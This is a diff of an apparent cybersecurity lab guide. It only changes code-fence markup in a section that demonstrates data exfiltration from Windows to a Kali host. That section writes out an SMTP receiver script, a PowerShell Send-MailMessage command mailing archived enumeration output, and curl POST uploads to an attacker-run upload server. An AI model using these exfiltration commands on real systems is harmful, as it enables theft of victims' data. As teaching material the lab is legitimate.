@@ -332,12 +332,12 @@ Two non-standard exfiltration methods are demonstrated below.
 Attackers can use STMP as a vehicle to exfiltrate data that has been previously collected, or as an initial access vector to drop malware.
 
 Install and start SMTP server on kali:
-'''
+```
 sudo apt install python3-aiosmtpd -y
-'''
+```
 
 Using cat to insert text into a file, run this command below for the receiver script
-'''
+```
 cat > /tmp/extract_smtp.py << 'EOF'
 from email import message_from_string
 import os
@@ -373,17 +373,17 @@ for part in msg.walk():
 
 print(f"Done. Extracted {saved} attachments.")
 EOF
-'''
+```
 
 Then run the script
-'''
+```
 python3 /tmp/extract_smtp.py
-'''
+```
 
 From Windows, run this one liner:
-'''
+```
 Send-MailMessage -From "champuser@lab.local" -To "kali@lab.local" -Subject "Exfiltrated Archives" -Body "All files attached" -Attachments "C:\temp\archives\enum_out.tar.gz","C:\temp\archives\enum_out_7z.zip","C:\temp\archives\enum_output_pscompress.zip","C:\temp\archives\enum_output.cab" -SmtpServer 10.0.17.37 -Port 25
-'''
+```
 
 [Video Demo](url)
 
@@ -393,21 +393,21 @@ Using post requests, attackers can send data from a client to a server and uploa
 
 On Kali download and start uploadserver:
 
-'''
+```
 sudo apt update && sudo apt install pipx -y
 pipx install uploadserver
 cd ~/Desktop
 uploadserver 8080
-'''
+```
 
 POST the files on windows
 
-'''
+```
 curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage1.7z"
 curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage2.tar.gz"
 curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage3.zip"
 curl.exe -X POST http://10.0.17.37:8080/upload -F "files=@C:\temp\enum_stage4.cab"
-'''
+```
 
 Verify the files landed on Kali
 
